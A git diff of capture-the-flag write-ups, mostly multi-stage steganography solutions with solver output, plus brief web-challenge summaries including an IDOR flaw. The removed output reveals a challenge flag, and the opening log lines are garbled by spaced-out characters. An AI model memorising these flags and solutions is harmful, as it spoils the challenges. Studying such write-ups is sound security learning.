-     p e r m = ( 3 ,   2 ,   1 ,   0 ) :   l b 0 = 3 2 0 7 0 7   ( t a r g e t = 3 4 0 0 3 7 ) 
- 
-         d o n e   p e r m = ( 3 ,   2 ,   1 ,   0 ) :   n o d e s = 3 0 0 0 2 0   f o u n d = F a l s e 
- 
-     p e r m = ( 2 ,   3 ,   0 ,   1 ) :   l b 0 = 3 5 9 2 1 7   ( t a r g e t = 3 4 0 0 3 7 ) 
- 
-     p e r m = ( 0 ,   3 ,   2 ,   1 ) :   l b 0 = 3 3 3 7 6 5   ( t a r g e t = 3 4 0 0 3 7 ) 
- 
-         d o n e   p e r m = ( 0 ,   3 ,   2 ,   1 ) :   n o d e s = 7 7 8 8   f o u n d = F a l s e 
- 
-     p e r m = ( 1 ,   0 ,   3 ,   2 ) :   l b 0 = 3 2 4 0 5 3   ( t a r g e t = 3 4 0 0 3 7 ) 
- 
-         d o n e   p e r m = ( 1 ,   0 ,   3 ,   2 ) :   n o d e s = 1 3 8 4 6 3   f o u n d = F a l s e 
- 
-     p e r m = ( 3 ,   0 ,   1 ,   2 ) :   l b 0 = 3 2 6 6 2 7   ( t a r g e t = 3 4 0 0 3 7 ) 
- 
-         d o n e   p e r m = ( 3 ,   0 ,   1 ,   2 ) :   n o d e s = 3 0 0 0 1 9   f o u n d = F a l s e 
- 
- 
 ```
 
 ## Verified Flag
@@ -10624,7 +8720,7 @@ Systematic Steganography analysis and verification resolved The Colours We Lost.
 ## Challenge Description
 > Direct inspection of D:\CTF\BypassCTF\drawer\The_Drawer_Ledger (1).png confirms an unmodified PNG container with standard chunk ordering and zero post-IEND data. Palette analysis reveals the exact 64×4 alias structure:
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Steganography/the-drawer-ledger)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Steganography/the-drawer-ledger/The_Drawer_Ledger%20%281%29.png)
 
 ## Triage & Core Vulnerability Summary
 Direct inspection of D:\CTF\BypassCTF\drawer\The_Drawer_Ledger (1).png confirms an unmodified PNG container with standard chunk ordering and zero post-IEND data. Palette analysis reveals the exact 64×4 alias structure:
@@ -10662,7 +8758,7 @@ Palette Deduplication: Canonicalize indexed PNG palettes by deduplicating identi
 ## Challenge Description
 > Two exhausted survivors documented the least glamorous part of crossing a ruined city. A Firefly survey team kept the same image as a stack of faulty exposures, with a final route somewhere in the recording. fyi, these images are ai generated, we ran out of memes xD
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Steganography/Ladder%20Tax)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Steganography/Ladder%20Tax/The_Ladder_Tax.png)
 
 ## Triage & Core Vulnerability Summary
 `The Ladder Tax` is a multi-stage steganography, tomography, combinatorial optimization, and lattice-cryptanalysis challenge packaged inside a single 129-frame Animated PNG (APNG): 1. **Hadamard Exposure Unmixing (Frames 1–8):** Recover 8 binary planes hidden across 8 unordered `R = -B` exposure frames, revealing a plain-text specification banner and two SHA-256-verified JSON shards (`LDR0` and `LDR1`). 2.
@@ -10675,81 +8771,25 @@ File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree
 ### Step 1: Locate the intact APNG and parse chunk metadata
 Copied `The_Ladder_Tax.png` into the workspace and parsed the PNG/APNG chunk sequence (`IHDR`, `acTL`, `fcTL`, `IDAT`, `fdAT`, `IEND`). Key output: Delay frequency check for frames `9–128`: `40` unique labels in `1..44`, each appearing exactly `3` times, missing `[17, 21, 32, 37]`.
 
-*Output (Step Output):*
-```text
-IHDR: 960x960 bd=8 ct=2
-   acTL: num_frames=129 num_plays=0
-     frame   0: seq=  0 960x960 @(0,0) delay=100/100 dop=0 bop=0
-     frame   1: seq=  1 576x176 @(64,300) delay=202/100 dop=0 bop=0
-     ...
-     frame   8: seq= 15 576x176 @(64,300) delay=203/100 dop=0 bop=0
-     frame   9: seq= 17 72x264 @(64,128) delay=8/100 dop=0 bop=0
-     ...
-     frame 128: seq=255 72x264 @(64,128) delay=23/100 dop=0 bop=0
-```
-
 - Screenshot: Apng Container Inspection (`./evidence/the-ladder-tax/01-apng-container-inspection.png`)
 
 ### Step 2: Extract the 8 Hadamard planes and recover `spec.json`
 Computed `diff = (frame - base)[::2, ::2, 0] // 2` for frames `1–8` sorted by delay `201..208`, checked all 128 sign vectors `w ∈ {±1}^8` (`w[0] = 1`), and extracted the 8 binary planes (`{-4, 4}`). - Plane 7 (`[1, 1, 1, 1, 1, -1, -1, -1]`) yielded the readable instruction image (`f18_combo1.png`).
-
-*Output (Step Output):*
-```text
-FOUND LDR1 comb=(0, 3, 5, 6) inv=0 len=2141 sha256_ok=True
-   FOUND LDR0 comb=(1, 2, 3, 4) inv=0 len=2141 sha256_ok=True
-   Joined length: 4282
-```
 
 - Screenshot: Hadamard Exposure Recovery (`./evidence/the-ladder-tax/02-hadamard-exposure-recovery.png`)
 
 ### Step 3: Decode the filter log anchors and 120 rung projection frames
 Decompressed `IDAT`/`fdAT` scanlines to extract the filter type byte of every scanline across Frame 0 and exposures `201..208`, decoded base-5 integers, and parsed the 120 `72×264` frames (`6×6` modules, polarity `R - B > 0`):
 
-*Output (Step Output):*
-```text
-Filter log length: 2368 Anchor count: 250
-   Parsed 250 anchors! First 5: [(10, 21, 43), (39, 18, 43), (20, 26, 62), (34, 32, 15), (14, 18, 52)]
-   frame 9 diff R/G/B uniq: [-3, 3] [0] [-3, 3]
-   frame 9 6x6 block std max: 0.0
-   Anchor labels check (polarity d>0):
-     lbl= 1: bad=0, total=58551
-     lbl= 2: bad=0, total=58551
-     lbl= 3: bad=0, total=58551
-     lbl= 4: bad=0, total=58551
-     lbl= 5: bad=0, total=58551
-     lbl= 6: bad=0, total=58551
-     lbl= 7: bad=0, total=58551
-     lbl=44: bad=0, total=58551
-```
-
 - Screenshot: Tomographic Reconstruction (`./evidence/the-ladder-tax/03-tomographic-reconstruction.png`)
 
 ### Step 4: Repair projections, match shuffled slopes, and reconstruct `M`
 Repaired all 32 unanchored labels uniquely using exact total `58551`, saved `data.npz`, and ran Hungarian assignment + 2-opt swaps against the anchor residual: Solved the `250 × 168` linear least-squares system for the 4 missing slopes `[9, 17, 25, 36]` and reconstructed `M`: Saved the exact matrix to `grid.txt`.
 
-*Output (Step Output):*
-```text
-Uniquely repaired: 40/40, ambiguous: 0
-   Initial std(av-mu): 17.63474252718196 After subtracting 8 known slopes: 16.080920176335844 expected: 15.951224791959906
-   After subtracting Hungarian 32 slopes, residual std: 9.96867529248867 expected for TRUE match: 5.317074930653302
-   Initial err=24844.82
-   Iter 0: err=13859.87, std=7.413, missing=[9, 20, 25, 36]
-   Iter 1: err=8867.81, std=5.955, missing=[9, 17, 25, 42]
-   Iter 2: err=6633.52, std=5.150, missing=[9, 17, 25, 36]
-   Iter 3: err=6633.52, std=5.150, missing=[9, 17, 25, 36]
-```
-
 - Screenshot: Optimal Route Verification (`./evidence/the-ladder-tax/04-optimal-route-verification.png`)
 
 ### Step 5: Solve the constrained shortest-path DP and decrypt the outer envelope
 Compiled and executed `solve_dp.cpp` (`g++ -O3`): Recovered optimal route (`path.json`, length `65`): Independently verified all constraints and decrypted `spec['sealed']` using `key = SHA256(compact_path_json)` and HMAC-SHA256 CTR stream: The decrypted JSON (`inner.json`) specified the HNP register over `p = 2^61 - 1` with 36 quantized...
-
-*Output (Step Output):*
-```text
-BEST primary=237 secondary=31603 best_d=1
-     d=0: 1022202248735 (238, 32287)
-     d=1: 1017907280755 (237, 31603)
-```
 
 - Screenshot: Final Flag Verification (`./evidence/the-ladder-tax/05-final-flag-verification.png`)
 
@@ -10807,14 +8847,6 @@ labels = Counter(f[5] for f in frames[9:])
 print("Unique projection labels:", len(labels))
 print("Copies per label:", sorted(set(labels.values())))
 print("Missing labels:", sorted(set(range(1,45))-labels.keys()))
-```
-
-*Output (Step Output):*
-```text
-Trial 1: FOUND z=[35900510938410147, 1710646391533624967, 737954183725865737, 1497640478797869895, 938270050401056517, 2177549792023700243], good=34/36!
-   Outlier indices (1-based): [20, 27]
-   SHA256 match: True (ffed46d5df098cd3c67a12f312b05e5304870d9b7c8ff1210a6bc3e18e412444)
-   FLAG: BYPASS_CTF{gr4v17y_h45_n0_jur15d1c710n}
 ```
 
 ## Verified Flag
@@ -10878,7 +8910,7 @@ Lossless Frame Sanitization: Re-encode raw/uncompressed surveillance exports wit
 ## Challenge Description
 > 🎮 Build Games is our brand-new browser arcade — sign in, climb the leaderboard, and play. Demo account: priya / priya123
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Web/Build%20Games)
+File: Artifact required
 
 ## Triage & Core Vulnerability Summary
 Build Games was an authenticated browser arcade with a player leaderboard, score submission and individual profile cards. The objective was to recover the flag from the private staff account. The vulnerability was Insecure Direct Object Reference (IDOR), a form of broken object-level access control in the player-profile route.
@@ -10937,7 +8969,7 @@ Deterministic verification across all Web stages recovered Build Games.
 ## Challenge Description
 > 
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Web/InternalOps)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Web/InternalOps/InternalOps%20PS.webp)
 
 ## Triage & Core Vulnerability Summary
 
